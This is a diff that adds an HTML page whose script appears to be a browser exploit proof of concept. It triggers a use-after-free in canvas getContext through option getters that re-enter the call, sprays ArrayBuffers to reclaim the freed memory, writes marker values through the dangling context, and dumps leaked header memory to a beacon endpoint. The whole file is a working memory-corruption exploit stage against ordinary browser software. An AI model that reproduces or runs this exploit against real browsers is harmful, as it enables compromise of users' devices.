@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4K AB spray immediate + header disclosure</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4K: AB spray IMMEDIATE after trigger (no pre-write) + header disclosure (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4K: f4j fix. f4j-A OOM'd writing through inner BEFORE any spray
+  (setTransform on unreclaimed freed slot goes haywire). f3/p635/f4g-C
+  proved canvas-spray-then-write works. Here: AB spray IMMEDIATELY after
+  trigger (no canvas spray, no pre-write). AB reclaim captures the freed
+  state slot S0. Then write known doubles through inner (slot = AB memory,
+  writes land in AB). Re-scan for known doubles = confirm reclaim. Dump
+  header region (8 doubles before first known double).
+
+  Two triggers: alpha 1x1 + desync 64x64 no-appendChild.
+
+  Beacons: image /beacon/F4K-<tag>?d=...
+  CRASH_CLASS: HIGH — run cold, one boot per attempt.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function bk(tag, d) {
+  var msg = tag + (d !== undefined ? ' ' + String(d).slice(0, 800) : '');
+  say(msg);
+  try {
+    new Image().src = '/beacon/F4K-' + encodeURIComponent(tag) +
+      '?d=' + encodeURIComponent(String(d === undefined ? '' : d).slice(0, 800));
+  } catch (e) {}
+}
+bk('START', navigator.userAgent.slice(0, 90));
+
+function f64hex(v) {
+  try {
+    var buf = new ArrayBuffer(8);
+    new Float64Array(buf)[0] = v;
+    var u = new Uint32Array(buf);
+    return ((u[1] >>> 0).toString(16)).padStart(8, '0') +
+           ((u[0] >>> 0).toString(16)).padStart(8, '0');
+  } catch (e) { return 'ERR'; }
+}
+function findKE(view, KE) {
+  for (var j = 0; j < view.length; j++) {
+    for (var k = 0; k < KE.length; k++) {
+      if (view[j] === KE[k]) return j;
+    }
+  }
+  return -1;
+}
+function runPhase(name, inner, KE) {
+  /* AB spray IMMEDIATELY — no write before this */
+  var abs = [];
+  for (var i = 0; i < 500; i++) abs.push(new ArrayBuffer(768));
+  bk(name + '-AB-SPRAY', abs.length + ' x 768B raw, no pre-write');
+
+  /* pre-write scan: any non-zero AB = reclaimed S0 with old state bytes */
+  var nzPre = 0;
+  for (var i = 0; i < abs.length; i++) {
+    var view = new Float64Array(abs[i]);
+    for (var j = 0; j < view.length; j++) {
+      if (view[j] !== 0) { nzPre++; break; }
+    }
+  }
+  bk(name + '-PRE-SCAN', nzPre + ' ABs non-zero before write (old S0 bytes survived?)');
+
+  /* now write known doubles through inner (slot = AB memory) */
+  try {
+    inner.setTransform(KE[0], KE[1], KE[2], KE[3], KE[4], KE[0] + KE[1]);
+    inner.lineWidth = KE[2];
+    inner.miterLimit = KE[3];
+    inner.globalAlpha = KE[4] / 10000;
+    bk(name + '-WROTE', 'ok ' + KE.join('/'));
+  } catch (e) { bk(name + '-WROTE', 'ERR:' + e.message); }
+
+  /* re-scan for known doubles */
+  var hits = 0, hitIdx = [];
+  for (var i = 0; i < abs.length; i++) {
+    var view = new Float64Array(abs[i]);
+    var ko = findKE(view, KE);
+    if (ko >= 0) { hits++; hitIdx.push(i); }
+  }
+  bk(name + '-RESULT', hits + ' ABs contain known doubles after write');
+
+  /* header dump for up to 3 hits */
+  for (var h = 0; h < Math.min(hits, 3); h++) {
+    var i = hitIdx[h];
+    var view = new Float64Array(abs[i]);
+    var ko = findKE(view, KE);
+    var start = Math.max(0, ko - 8);
+    var dump = [];
+    for (var k = start; k < Math.min(ko + 8, view.length); k++) dump.push('[' + k + ']=' + f64hex(view[k]));
+    bk(name + '-HEADER', 'AB[' + i + '] ko=' + ko + ' ' + dump.join(' '));
+  }
+
+  if (hits === 0) {
+    /* no reclaim by known doubles — check any non-zero post-write */
+    var nzPost = 0;
+    for (var i = 0; i < abs.length; i++) {
+      var view = new Float64Array(abs[i]);
+      var allZero = true;
+      for (var j = 0; j < view.length; j++) {
+        if (view[j] !== 0) { allZero = false; break; }
+      }
+      if (!allZero) {
+        nzPost++;
+        if (nzPost <= 3) {
+          var dump = [];
+          for (var k = 0; k < 16; k++) dump.push(f64hex(view[k]));
+          bk(name + '-NONZERO', 'AB[' + i + '] ' + dump.join(' '));
+        }
+      }
+    }
+    bk(name + '-NZPOST', nzPost + ' ABs non-zero after write');
+  }
+}
+
+var tc = document.createElement('canvas');
+if (!tc.getContext('bitmaprenderer')) { bk('DEAD', 'no bmr'); throw new Error('no bmr'); }
+bk('P0', 'bmr OK');
+tc = null;
+
+/* Phase A: alpha 1x1 */
+bk('A-START', 'alpha trigger, AB spray immediate');
+var innerA = null;
+var cvA = document.createElement('canvas');
+cvA.width = 1; cvA.height = 1;
+var optsA = {};
+Object.defineProperty(optsA, 'alpha', {
+  get: function () { innerA = cvA.getContext('2d'); return true; }
+});
+try { cvA.getContext('bitmaprenderer', optsA); } catch (e) {}
+if (!innerA) { bk('A-FAIL', 'no inner'); }
+else {
+  runPhase('A', innerA, [1618.0339, 2718.2818, 3141.5926, 1123.5813, 1324.6172]);
+}
+bk('A-DONE', 'survived');
+
+/* Phase B: desync 64x64 no appendChild */
+bk('B-START', 'desync 64x64 no appendChild, AB spray immediate');
+var innerB = null;
+var cvB = document.createElement('canvas');
+cvB.width = 64; cvB.height = 64;
+var optsB = {};
+Object.defineProperty(optsB, 'desynchronized', {
+  get: function () { innerB = cvB.getContext('2d'); return false; }
+});
+var outerB = null;
+try { outerB = cvB.getContext('2d', optsB); } catch (e) {}
+if (!innerB) { bk('B-FAIL', 'no inner'); }
+else if (innerB === outerB) { bk('B-FAIL', 'inner===outer no UAF'); }
+else {
+  bk('B-UAF-OK', 'inner!=outer');
+  runPhase('B', innerB, [2233.4455, 3344.5566, 4455.6677, 5566.7788, 6677.8899]);
+}
+bk('B-DONE', 'survived');
+bk('DONE', 'all phases complete');
+</script>
+</body>
+</html>
